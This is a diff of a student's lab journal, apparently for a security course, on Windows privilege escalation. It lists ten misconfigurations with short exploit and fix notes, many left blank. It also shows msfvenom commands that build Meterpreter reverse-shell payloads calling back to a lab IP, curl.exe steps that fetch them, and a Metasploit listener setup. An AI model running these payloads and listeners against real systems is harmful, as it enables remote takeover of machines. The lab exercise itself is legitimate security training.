@@ -14,17 +14,108 @@ Run:
 <img width="455" height="260" alt="image" src="https://github.com/user-attachments/assets/c3db2ee3-383d-4076-bb7a-d41c727c6fc4" />
 
 ***
-### Tech Journal Questions: 
-1. Document the bypass method.
-   * .
-2. Document the 10 vulnerabilities to explain how it elevates privileges. This should explain what specific weakness is being exploited.
-   * .
-3. Provide links to  resources that show how to exploit the vulnerabilities.
-   * .
-4. Write a short summary on how to exploit each vulnerability.
-   * .
-5. Write a short summary on how to fix each vulnerability.
-   * .
+## Tech Journal Questions: 
+* Document the bypass method.
+   * I ended up giving the bypass method to CurrentUser for ease. 
+
+### Document the 10 vulnerabilities to explain how it elevates privileges. This should explain what specific weakness is being exploited.
+1. [Unquoted Service Path - VulnSvc](https://medium.com/@SumitVerma101/windows-privilege-escalation-part-1-unquoted-service-path-c7a011a8d8ae)
+* Occurs when a Windows service path contains spaces and lacks enclosing quotation marks.
+* Write a short summary on how to exploit each vulnerability.
+   * If an attacker has permissions to an earlier parent file and adds a .exe, windows will execute it with elevated permissions upon service startup. 
+* Write a short summary on how to fix each vulnerability.
+  * To fix you can either always put commands in quotation marks or change permissions to only elevated users can write and modify root folders/directories.
+
+***
+
+2. [AlwaysInstallElevated - HKLM + HKCU](https://learn.microsoft.com/en-us/windows/win32/msi/alwaysinstallelevated)
+* A Windows policy that forces the Windows Installer (msiexec) to run any .msi package with highest-level SYSTEM privileges, even when launched by a standard, unprivileged user.
+* Write a short summary on how to exploit each vulnerability.
+   * To install a package with elevated privileges, set the AlwaysInstallElevated value to 1 under both of the following registry keys:
+> HKEY_CURRENT_USER\Software\Policies\Microsoft\Windows\Installer
+
+> HKEY_LOCAL_MACHINE\Software\Policies\Microsoft\Windows\Installer
+
+* Write a short summary on how to fix each vulnerability.
+   * You can either set both keys to 0, remove them completely, or create a group policy to disable the always install with elevated priviledges to disabled. 
+
+***
+
+3. [Weak Service Permissions - WeakSvc](https://www.ired.team/offensive-security/privilege-escalation/weak-service-permissions)
+* A low privileged user is allowed to change service configuration and overwrite the binary the service launches when it starts.
+* Write a short summary on how to exploit each vulnerability.
+   * ...
+* Write a short summary on how to fix each vulnerability.
+   * ...
+* [Additional Resource](https://github.com/nickvourd/Windows-Local-Privilege-Escalation-Cookbook/blob/master/Notes/WeakServicePermissions.md)
+
+***
+
+4. [Weak Registry Permissions - RegSvc](https://github.com/nickvourd/Windows-Local-Privilege-Escalation-Cookbook/blob/master/Notes/WeakRegistryPermissions.md#exploitation)
+* Allows an unprivileged user to escalate privileges to _NT AUTHORITY\SYSTEM_ by modifying the service's ImagePath registry key to point to a malicious binary.
+* Write a short summary on how to exploit each vulnerability.
+   * ...
+* Write a short summary on how to fix each vulnerability.
+   * Adjust permissions on registry hives initiated through this mechanism
+
+***
+
+5. [DLL Hijacking - DLLHijackSvc](https://securityscorecard.com/blog/what-is-dll-hijacking-understanding-and-preventing-the-threat/)
+* Occurs when an application searches for a required Dynamic Link Library (DLL) in an insecure directory, allowing an attacker to place a malicious DLL in that path and execute code.
+* Write a short summary on how to exploit each vulnerability.
+   * Exploit by tricking a legitimate Windows application into loading a malicious DLL instead of the intended one.
+* Write a short summary on how to fix each vulnerability.
+   * Secure the DLL Search Order and restrict File System Permissions
+
+***
+
+6. [Missing Service Binary - MissingBinSvc](https://www.ired.team/offensive-security/privilege-escalation/unquoted-service-paths)
+* Write a short summary on how to exploit each vulnerability.
+   * ...
+* Write a short summary on how to fix each vulnerability.
+   *  ...
+
+
+***
+
+7. [Writable PATH Directory](https://attack.mitre.org/techniques/T1574/007/) 
+* Write a short summary on how to exploit each vulnerability.
+   *  ...
+
+* Write a short summary on how to fix each vulnerability.
+   *  ...
+
+
+***
+
+8. [Startup Folder Permissions](https://attack.mitre.org/techniques/T1547/001/)
+* Write a short summary on how to exploit each vulnerability.
+   *  ...
+
+* Write a short summary on how to fix each vulnerability.
+   *  ...
+
+
+***
+
+9. [Unattend.xml with Credentials](https://github.com/nickvourd/Windows-Local-Privilege-Escalation-Cookbook/blob/master/Notes/AnswerFiles.md)
+* Write a short summary on how to exploit each vulnerability.
+   *  Exploit Unattended files by reading their contents to obtain encoded passwords and gain unauthorized access to privileged accounts or sensitive resources.
+
+* Write a short summary on how to fix each vulnerability.
+   *  Ensure that password fields utilize strong encryption formats, or consider removing them if they are not necessary for the use of these files.
+
+
+***
+
+10. [Scheduled Task - VulnScheduledTask](https://attack.mitre.org/techniques/T1053/005/)
+* Write a short summary on how to exploit each vulnerability.
+   *  Attackers can use the netapi32 library and Windows Management Instrumentation (WMI) to create a scheduled task
+
+* Write a short summary on how to fix each vulnerability.
+   *  ...
+
+
 
 # Task 3: *SKIP TASK*
 
@@ -38,6 +129,15 @@ Run:
    * `msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.49 LPORT=4444 -f exe > svchost64.exe`
    * `msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.49 LPORT=4444 -f msi > elevate.msi`
 
+***
+<img width="455" height="91" alt="image" src="https://github.com/user-attachments/assets/ff301bcc-fb90-4482-8966-aeade1e8b885" />
+
+***
+<img width="460" height="65" alt="image" src="https://github.com/user-attachments/assets/55ca5bf6-a428-4a72-979d-2832bca86ec8" />
+
+***
+
+
 * Set up another connection on a kali port with the following command: 
    * `python3 -m http.server 8000`
 
@@ -46,21 +146,59 @@ Run:
    * `curl.exe http://10.0.17.49:8000/svchost64.exe -o svchost64.exe`
    * `curl.exe http://10.0.17.49:8000/elevate.msi -o elevate.msi`
 
+***
+<img width="475" height="154" alt="image" src="https://github.com/user-attachments/assets/9ac75896-d62d-4bb8-a12d-3566cb1c87ce" />
+
+***
+
 ### Kali VM: 
 * Open the msfconsole with the following command: 
    * `msfconsole -q`
+
+***
+<img width="326" height="57" alt="image" src="https://github.com/user-attachments/assets/890fd29a-ecb9-4ee7-890a-116177627b09" />
+
+***
+
 * Input this into the console
-   * jobs -K 
-   * use exploit/multi/handler
-   * set payload windows/x64/meterpreter/reverse_tcp
-   * set LHOST <IP>
-   * set LPORT <PORT>
-   * set ExitOnSession false
-   * exploit -j
+   * `jobs -K`
+   * `use exploit/multi/handler`
+   * `set payload windows/x64/meterpreter/reverse_tcp`
+   * `set LHOST <IP>`
+   * `set LPORT <PORT>`
+   * `set ExitOnSession false`
+   * `exploit -j`
+
+***
+<img width="330" height="236" alt="image" src="https://github.com/user-attachments/assets/c833e786-3509-4db8-ab8d-aa8f0fbcf911" />
+
+***
 
 * To confirm that it is running on the background of windows: 
-   * jobs
+   * `jobs`
 
+***
+<img width="450" height="191" alt="image" src="https://github.com/user-attachments/assets/97bad473-0636-4cf5-b740-e9d71ef25424" />
+
+***
+
+# Task 5: Exploit vulnerabilities
+* *Objective*: Exploit vulnerabilities.
+   * Exploit 3 of the 10 vulnerabilities to obtain SYSTEM level privileges using the ‘champuser’ account. Use the resources found from Task #3.
+
+## Vulnerability 1: 
+
+
+## Vulnerability 2: 
+
+
+## Vulnerability 3: 
+
+# Reflection: 
+1. What did you like the most about this assignment?
+   * ..
+2. What did you like the least about this assignment?
+   * ..
 
 
 
